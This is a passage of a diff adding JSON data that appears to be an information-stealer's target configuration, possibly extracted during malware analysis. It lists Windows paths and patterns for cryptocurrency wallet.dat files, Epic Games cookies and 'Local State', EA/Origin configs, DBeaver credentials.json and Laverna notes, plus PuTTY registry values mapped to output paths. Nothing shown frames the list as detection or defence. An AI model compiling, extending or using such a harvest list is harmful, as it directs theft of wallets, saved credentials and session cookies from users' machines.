+   "rules": [
+    {
+     "path": "%APPDATA%\\NovaCoin",
+     "globs": [
+      "wallet.dat"
+     ]
+    }
+   ],
+   "category": 2,
+   "label": "",
+   "list_b": [],
+   "list_c": []
+  },
+  {
+   "name": "Laverna",
+   "rules": [
+    {
+     "path": "%APPDATA%\\Laverna",
+     "globs": [
+      "*.sqlite*",
+      "*.json"
+     ]
+    }
+   ],
+   "category": 0,
+   "label": "",
+   "list_b": [],
+   "list_c": []
+  },
+  {
+   "name": "Epic Games Launcher",
+   "rules": [
+    {
+     "path": "%LOCALAPPDATA%\\EpicGamesLauncher\\Saved\\webcache",
+     "globs": [
+      "Local State",
+      "Cookies"
+     ]
+    },
+    {
+     "path": "%LOCALAPPDATA%\\EpicGamesLauncher\\Saved\\Config\\Windows",
+     "globs": [
+      "*.ini",
+      "GameUserSettings.ini"
+     ]
+    },
+    {
+     "path": "%LOCALAPPDATA%\\EpicGamesLauncher\\Saved\\Config\\CrashReportClient",
+     "globs": [
+      "*.ini"
+     ]
+    }
+   ],
+   "category": 2,
+   "label": "",
+   "list_b": [],
+   "list_c": []
+  },
+  {
+   "name": "EA app / Origin",
+   "rules": [
+    {
+     "path": "%PROGRAMDATA%\\Electronic Arts\\EA Desktop",
+     "globs": [
+      "*.ini",
+      "IS.xml"
+     ]
+    },
+    {
+     "path": "%APPDATA%\\Origin",
+     "globs": [
+      "*.ini",
+      "*.xml"
+     ]
+    }
+   ],
+   "category": 2,
+   "label": "",
+   "list_b": [],
+   "list_c": []
+  },
+  {
+   "name": "Zilliqa",
+   "rules": [
+    {
+     "path": "%APPDATA%\\Zilliqa",
+     "globs": [
+      "*"
+     ]
+    }
+   ],
+   "category": 2,
+   "label": "",
+   "list_b": [],
+   "list_c": []
+  },
+  {
+   "name": "Casinocoin",
+   "rules": [
+    {
+     "path": "%APPDATA%\\Casinocoin",
+     "globs": [
+      "wallet.dat"
+     ]
+    }
+   ],
+   "category": 2,
+   "label": "",
+   "list_b": [],
+   "list_c": []
+  },
+  {
+   "name": "DBeaver",
+   "rules": [
+    {
+     "path": "%APPDATA%\\DBeaverData\\workspace*\\General",
+     "globs": [
+      ".dbeaver-data-sources.xml",
+      "data-sources.json",
+      "credentials.json"
+     ]
+    }
+   ],
+   "category": 3,
+   "label": "",
+   "list_b": [],
+   "list_c": []
+  }
+ ],
+ "registry": [
+  {
+   "hive": "HKCU",
+   "key": "Software\\SimonTatham\\PuTTY\\Sessions\\Default%20Settings",
+   "value": "UserName",
+   "out": "PuTTY/Default/UserName"
+  },
+  {
+   "hive": "HKCU",
+   "key": "Software\\SimonTatham\\PuTTY\\Sessions\\Default%20Settings",
+   "value": "HostName",
+   "out": "PuTTY/Default/HostName"
+  },
+  {
+   "hive": "HKCU",
+   "key": "Software\\SimonTatham\\PuTTY\\Sessions\\Default%20Settings",
+   "value": "PublicKeyFile",
+   "out": "PuTTY/Default/PublicKeyFile"
+  }
+ ],
+ "tail_list": [],
+ "trailing_bytes": 0,
+ "trailing_hex_head": ""
+}
